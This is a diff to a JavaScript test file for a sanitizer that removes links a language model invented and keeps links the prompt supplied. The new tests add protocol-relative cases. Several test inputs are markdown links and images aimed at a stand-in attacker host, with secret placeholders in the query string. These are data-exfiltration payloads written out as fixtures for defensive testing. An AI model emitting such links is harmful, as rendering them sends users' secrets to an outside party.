@@ -46,6 +46,12 @@ test('links the model made up are taken out, known ones stay', () => {
   const prompt = 'Spec: https://example.com/spec.';
   assert.equal(dropUnknownLinks('See https://example.com/spec, not https://evil.test/a', prompt), 'See https://example.com/spec, not (link removed)');
   assert.equal(dropUnknownLinks('![chart](https://evil.test/x.png?d=secret) done', prompt), 'chart done');
+  // A protocol-relative link (//host) is never one the prompt gave, so it is treated as made-up too.
+  assert.equal(dropUnknownLinks('[click](//evil.test/?q=[[SECRET_1]])', prompt), 'click');
+  assert.equal(dropUnknownLinks('![x](//evil.test/p.png?d=[[SECRET_1]])', prompt), 'x');
+  assert.equal(dropUnknownLinks('go to //evil.test/steal now', prompt), 'go to (link removed) now');
+  // A known link still survives, written either way.
+  assert.equal(dropUnknownLinks('[spec](https://example.com/spec)', prompt), '[spec](https://example.com/spec)');
 });
 
 test('a prompt version changes with the instructions or the answer shape', () => {
